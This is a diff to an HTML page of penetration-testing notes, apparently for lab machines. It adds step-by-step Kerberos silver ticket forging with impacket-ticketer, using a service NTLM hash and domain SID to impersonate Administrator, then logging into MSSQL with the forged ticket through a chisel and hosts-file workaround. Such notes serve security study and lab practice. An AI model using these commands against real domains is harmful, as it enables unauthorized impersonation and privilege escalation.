@@ -360,28 +360,51 @@ S-1-5-21-1987370270-658905905-1781884369</code></pre>
                             
                             <h4>From Linux</h4>
                             <ul>
-                            <p>Can be performed when an attack gains the NTLM hash of a service account of a SPN (SQL_SVC, svc_exchange...)</p>
+                            <p>Can be performed when during an exploitation we gain the NTLM hash of a service account of a SPN (SQL_SVC, svc_exchange...)</p>
                             <p>With that key we can create a TGS for that service</p>
                             <p>But, the ticket is false and is firmed using the key of the service therefor the service accepts as a valid ticket eventhough the ticket has no passed through the KDC</p>
+                            <p>That way we can impersonate any user</p>
                             <br>
                             <p>In order to perform this attack you'll need the following</p>
                             
                             <p>Generate HASH NTLM from the password of the service account. <a class="notion-link" href="https://www.browserling.com/tools/ntlm-hash">Use this website</a></p>
                             <p>Get domain SUID. Domain needs to be formatted and last part must be removed</p>
-                            <pre><code class="language-bash">SELECT SUSER_SID('signed\mssqlsvc');</code></pre>
+                            <pre><code class="language-bash">SELECT SUSER_SID('signed\mssqlsvc');  #This is from inside the MSSQL server.
+whoami /user #Other ways to obtain it from windows</code></pre>
                             <p>Using ticketer to forge a ticket impersonating IT user </p>
-                            <pre><code class="language-bash">ticketer.py -nthash ef699384c3285c54128a3ee1ddb1a0cc \                  
--domain-sid S-1-5-21-4088429403-1159899800-2753317549 \
--domain signed.htb \
--spn MSSQLSvc/dc01.signed.htb:1433 \
--user-id 1103 \
--groups 1105 \        
-IT</code></pre>
+
+                            <pre><code class="language-bash">impacket-ticketer -nthash E3A0168BC21CFB88B95C954A5B18F57C \                 
+  -domain-sid S-1-5-21-1969309164-1513403977-1686805993 \  #This is the domain SUID
+  -domain nagoya-industries.com \                          #This is the domain name
+  -spn MSSQL/nagoya.nagoya-industries.com \                #This is the SPN of the service (This is a fixed parameter by micrsoft MSSQLSvc, HTTP, CIFS, LDAP, HOST)
+  -user-id 500 \                                           #This is the user ID of the user which we are impersonating. This can be obtained from the last part of the domain SUID
+Administrator                                              #The user we would like to impersonate</code></pre>
+
+<div class="button" onclick="toggleDiv()">Here goes another example with group parameters</div>
+                                <div id="foldedDiv" class="content">
+                                    <pre><code class="language-powershell">ticketer.py -nthash ef699384c3285c54128a3ee1ddb1a0cc \                  
+-domain-sid S-1-5-21-4088429403-1159899800-2753317549 \    #This is the domain SUID
+-domain signed.htb \                                       #This is the domain name
+-spn MSSQLSvc/dc01.signed.htb:1433 \                       #This is the SPN of the service (This is a fixed parameter by micrsoft MSSQLSvc, HTTP, CIFS, LDAP, HOST)
+-user-id 1103 \                                            #This is the user ID of the user which we are impersonating. This can be obtained from the last part of the domain SUID
+-groups 1105 \                                             
+IT</code></pre>    
+                                </div>
+
+
                             <p>Remember that -user-id and -groups are from the user which you are impersonating. -user-id can be obtained from last part of domain SUID</p>    
                             <pre><code class="language-bash"> export KRB5CCNAME=/home/kali/Downloads/IT.ccache</code></pre>
                             <p>Login using the ticket exported</p>
                             <pre><code class="language-bash">mssqlclient.py dc01.signed.htb -k</code></pre>
-                            </ul>    
+                            <p>In some ocasions you will have to use chisel because the MSSQL service will not be accesible from outside so in that case youll have to modify the /etc/hosts file</p>
+                            <div class="button" onclick="toggleDiv()">Silver ticket with MSSQL running locally</div>
+                                <div id="foldedDiv" class="content">
+                                    <p>Modify the /etc/hosts file</p>
+                                    <pre><code class="language-powershell">127.0.0.01 dc01.signed.htb</code></pre>
+                                    <p>Attempt to connect to the MSSQL service again</p> 
+                                    <pre><code class="language-powershell">impacket-mssqlclient -k nagoya.nagoya-industries.com -port 1433 -windows-auth -no-pass</code></pre>
+                                </div>
+                        </ul>    
                                 
                         
                         </ul>
@@ -731,6 +754,16 @@ psexec.py LOGISTICS.INLANEFREIGHT.LOCAL/hacker@academy-ea-dc01.inlanefreight.loc
             sidebarList.appendChild(listItem);
         });
 }
+
+const botones = document.querySelectorAll(".button");
+
+    botones.forEach(boton => {
+    boton.addEventListener("click", () => {
+        const contenido = boton.nextElementSibling;
+        contenido.style.display =
+        contenido.style.display === "block" ? "none" : "block";
+    });
+    });
 
 
     // Asegurarse de que ambas funciones se ejecuten después de que todo el contenido esté listo
